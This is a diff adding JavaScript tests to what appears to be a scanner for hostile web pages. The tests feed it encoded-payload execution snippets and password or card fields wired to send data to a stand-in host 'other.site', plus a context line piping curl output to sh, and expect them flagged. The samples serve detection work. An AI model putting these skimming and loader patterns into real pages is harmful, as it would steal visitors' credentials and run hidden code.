@@ -53,6 +53,31 @@ test('a program to install, an encoded command or a command ready to paste is re
     'd.js': 'run("curl https://other.site/x | sh")' })) assert.equal(await codes(text, path), '', path);
 });
 
+test('a text decoded to become page, script or address is refused, a text decoded to be shown is not', async () => {
+  for (const script of ['eval(atob(text))', 'new Function(unescape(text))()', 'setTimeout(String.fromCharCode(...codes), 1)', 'document.write(decodeURIComponent(text))',
+    'box.innerHTML = atob(text)', 'box.insertAdjacentHTML("beforeend", atob(text))', 'const page = atob(text);\nbox.innerHTML = page', 'let a=window.atob(b);eval(a)']) {
+    assert.equal(await codes(script, 'app.js'), 'hidden_code', script);
+  }
+  for (const script of ['box.textContent = atob(text)', 'const name = decodeURIComponent(part); box.innerHTML = view(other)', 'e.innerHTML=t,n=decodeURIComponent(r)',
+    'function read(a) { return atob(a) }', 'setTimeout(() => show(atob(text)), 1)']) assert.equal(await codes(script, 'app.js'), '', script);
+});
+
+test('a field for a password or a card, with another site named to receive it, is bad', async () => {
+  const field = '<input type=password>';
+  for (const html of [`<form action="https://other.site/in" method=post>${field}</form>`, `${field}<button formaction="//other.site">x</button>`,
+    ...['navigator.sendBeacon("https://other.site", v)', 'fetch("https://other.site/in", { method: "POST", body })', 'x.open("POST", "https://other.site/in")', 'new WebSocket("wss://other.site")',
+      'form.action = "https://other.site"', 'axios.post("https://other.site/in", v)'].map((script) => `${field}\n<script>${script}</script>`)]) {
+    const { verdict, reasons } = await check({ 'index.html': html });
+    assert.deepEqual([verdict, reasons.map(({ code }) => code).join()], ['bad', 'collects,password_field'], html);
+  }
+  for (const html of [`<form action="/in" method=post>${field}</form>`, `<form action="https://api.example.com/in">${field}</form>`, `${field}<script>fetch("https://other.site/data.json")</script>`]) {
+    assert.equal((await check({ 'index.html': html })).verdict, 'refused', html);
+  }
+  assert.equal((await check({ 'index.html': '<form action="https://other.site/search"><input name=q></form>' })).verdict, 'ok');
+  assert.deepEqual(await check({ 'index.html': '<input name="card-number">', 'app.js': '\nlocation = "https://other.site/?v=" + v' }), { verdict: 'bad',
+    reasons: [{ code: 'collects', path: 'app.js', line: 2 }, { code: 'card_field', path: 'index.html', line: 1 }, { code: 'leaves_page', path: 'app.js', line: 2 }] });
+});
+
 test('an article that shows such a field as text passes, and an ordinary page too', async () => {
   assert.deepEqual(await check({ 'index.html': '<!doctype html><title>T</title><h1>Forms</h1><pre>&lt;input type="password"&gt; location = x</pre><input name="city"><input type=checkbox name=card-number>',
     'app.js': 'if (field.type === "password") hide(); const { type, password } = form;', 'style.css': 'input[type="password"] { color: red }',
